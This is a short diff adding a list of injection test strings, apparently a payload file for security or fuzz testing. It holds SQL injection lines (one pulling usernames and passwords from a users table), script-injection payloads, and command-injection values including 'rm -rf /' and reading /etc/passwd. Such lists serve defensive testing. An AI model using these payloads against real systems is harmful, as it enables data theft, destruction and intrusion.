@@ -1,0 +1,7 @@
+' OR 1=1 --
+' UNION SELECT username,password FROM users --
+<script>alert(1)</script>
+<img src=x onerror=alert(1)>
+; rm -rf /
+&& cat /etc/passwd
+| ls -la
